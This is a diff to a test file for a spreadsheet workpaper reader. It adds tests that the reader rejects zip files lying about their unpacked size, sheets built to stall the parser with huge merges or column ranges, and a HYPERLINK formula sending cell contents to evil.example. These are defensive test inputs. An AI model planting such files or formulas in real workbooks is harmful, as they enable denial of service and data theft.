@@ -1,7 +1,7 @@
 /** Reading .xlsx workpapers: every labelled one, and files as people really save them. */
 import { readFileSync } from "node:fs";
 import { join } from "node:path";
-import { deflateRawSync } from "node:zlib";
+import { crc32, deflateRawSync, inflateRawSync } from "node:zlib";
 import type ExcelJS from "exceljs";
 import { describe, expect, it } from "vitest";
 import { buildWorkbook } from "../../scripts/build-workpapers.js";
@@ -40,6 +40,22 @@ describe("readWorkpaper", () => {
       legend: legend.map(withoutRow),
       conclusion: conclusion.text,
     }).toEqual(item.sheet);
+  });
+
+  it("reads the empty template people can download, which holds nobody's work", async () => {
+    const file = new URL("../../../web/public/workpaper-template.xlsx", import.meta.url);
+    const noAmounts = { per_client: null, per_audit: null, tick: "" };
+    expect(await readWorkpaper(readFileSync(file))).toEqual({
+      header: { client: "", period_end: "", reference: "", title: "", objective: "" },
+      signoff: { preparer: { initials: "", date: "" }, reviewer: { initials: "", date: "" } },
+      // The formula of the first line. Without a line, a sheet isn't the template.
+      lines: [{ row: 10, description: "", source: "", ...noAmounts, difference: 0 }],
+      totals: { row: 16, ...noAmounts, difference: null },
+      trial_balance: { row: 17, reference: "", amount: null, tick: "" },
+      unreconciled: { row: 18, amount: null },
+      legend: [],
+      conclusion: { row: 26, text: "" },
+    });
   });
 
   it("uses a formula's result, also when it is zero", async () => {
@@ -109,22 +125,122 @@ describe("readWorkpaper", () => {
     expect(bomb.length).toBeLessThan(MAX_FILE_BYTES);
     expect(await refusal(bomb)).toEqual({ code: "file_too_large" });
   });
+
+  it("measures the unpacked size itself, whatever the file says", async () => {
+    const large = Buffer.alloc(40 * 1024 * 1024);
+    const lying = zip("xl/workbook.xml", large, { statedSize: 100 });
+    expect(await refusal(lying)).toEqual({ code: "file_too_large" });
+    // The index says there is one entry, and has two.
+    const small = zip("a.txt", Buffer.from("a"));
+    expect(await refusal(joined(small, zip("xl/workbook.xml", large)))).toEqual({
+      code: "file_too_large",
+    });
+  });
+
+  it("gives up on a small file that would keep the reader busy, without holding others up", async () => {
+    // Under 10 KB. The library visits every cell of a range, one by one.
+    const attacks: Record<string, (xml: string) => string> = {
+      "a merge of the whole sheet": (xml) =>
+        xml.replace(
+          "</sheetData>",
+          '</sheetData><mergeCells><mergeCell ref="H1:XFD1048576"/></mergeCells>',
+        ),
+      "a very wide sheet": (xml) =>
+        xml.replace(
+          "<sheetData>",
+          '<cols><col min="1" max="4000000000" width="9"/></cols><sheetData>',
+        ),
+    };
+    const good = Buffer.from(await saved(() => {}));
+    for (const [name, change] of Object.entries(attacks)) {
+      const file = rezipped(good, /worksheets\/sheet1\.xml$/, change);
+      expect(file.length, name).toBeLessThan(10_000);
+      let ticks = 0;
+      const timer = setInterval(() => ticks++, 50);
+      expect(await refusal(file), name).toEqual({ code: "file_too_large" });
+      clearInterval(timer);
+      expect(ticks, name).toBeGreaterThan(3);
+    }
+  }, 40_000);
+
+  it("takes values only: no formula, link or macro of the file is kept or followed", async () => {
+    const bytes = await saved((sheet) => {
+      sheet.getCell("A10").value = {
+        formula: 'HYPERLINK("http://evil.example/?x="&B1,"Bank")',
+        result: "Bank",
+      };
+      sheet.getCell("A11").value = { text: "Petty cash", hyperlink: "http://evil.example/" };
+      sheet.getCell("B4").value = "=1+1";
+    });
+    const workpaper = await readWorkpaper(bytes);
+    expect(workpaper.lines.slice(0, 2).map((l) => l.description)).toEqual(["Bank", "Petty cash"]);
+    expect(workpaper.header.title).toBe("=1+1");
+    expect(JSON.stringify(workpaper)).not.toMatch(/evil|HYPERLINK/);
+  });
 });
 
-/** A zip file with one entry. The checksum is left out, since nothing here gets that far. */
-function zip(name: string, data: Buffer): Uint8Array {
+/** Every entry of a zip file, unpacked. */
+function entriesOf(file: Buffer): [string, Buffer][] {
+  const end = file.lastIndexOf(Buffer.from("PK\x05\x06", "latin1"));
+  const entries: [string, Buffer][] = [];
+  let at = file.readUInt32LE(end + 16);
+  while (file.readUInt32LE(at) === 0x02014b50) {
+    const length = file.readUInt16LE(at + 28);
+    const name = file.toString("utf8", at + 46, at + 46 + length);
+    const local = file.readUInt32LE(at + 42);
+    const start = local + 30 + file.readUInt16LE(local + 26) + file.readUInt16LE(local + 28);
+    const packed = file.subarray(start, start + file.readUInt32LE(at + 20));
+    entries.push([name, file.readUInt16LE(at + 10) === 8 ? inflateRawSync(packed) : packed]);
+    at += 46 + length + file.readUInt16LE(at + 30) + file.readUInt16LE(at + 32);
+  }
+  return entries;
+}
+
+function rezipped(file: Buffer, which: RegExp, change: (xml: string) => string): Uint8Array {
+  const changed = entriesOf(file).map(([name, data]) => {
+    const next = which.test(name) ? Buffer.from(change(data.toString("utf8"))) : data;
+    if (which.test(name) && next.equals(data)) throw new Error("nothing was changed");
+    return zip(name, next, { checksum: crc32(next) });
+  });
+  return changed.reduce((all, one) => joined(all, one));
+}
+
+/** Two zip files as one. The index still counts one entry, as in a file that lies. */
+function joined(a: Uint8Array, b: Uint8Array): Uint8Array {
+  const parts = [a, b].map((bytes) => {
+    const file = Buffer.from(bytes);
+    const end = file.length - 22;
+    const index = file.readUInt32LE(end + 16);
+    return { data: file.subarray(0, index), index: Buffer.from(file.subarray(index, end)) };
+  });
+  const [first, second] = parts as [(typeof parts)[number], (typeof parts)[number]];
+  second.index.writeUInt32LE(first.data.length, 42);
+  const end = Buffer.from(a.slice(-22));
+  end.writeUInt32LE(first.index.length + second.index.length, 12);
+  end.writeUInt32LE(first.data.length + second.data.length, 16);
+  return new Uint8Array(Buffer.concat([first.data, second.data, first.index, second.index, end]));
+}
+
+/** A zip file with one entry. */
+function zip(
+  name: string,
+  data: Buffer,
+  { statedSize = data.length, checksum = 0 } = {},
+): Uint8Array {
   const packed = deflateRawSync(data);
   const local = Buffer.alloc(30);
   local.writeUInt32LE(0x04034b50, 0);
   local.writeUInt16LE(8, 8);
   local.writeUInt32LE(packed.length, 18);
-  local.writeUInt32LE(data.length, 22);
+  local.writeUInt32LE(checksum, 14);
+  local.writeUInt32LE(statedSize, 22);
   local.writeUInt16LE(name.length, 26);
   const central = Buffer.alloc(46);
   central.writeUInt32LE(0x02014b50, 0);
   central.writeUInt16LE(8, 10);
   central.writeUInt32LE(packed.length, 20);
-  central.writeUInt32LE(data.length, 24);
+  central.writeUInt32LE(checksum, 16);
+  central.writeUInt32LE(statedSize, 24);
   central.writeUInt16LE(name.length, 28);
   const start = local.length + name.length + packed.length;
   const end = Buffer.alloc(22);
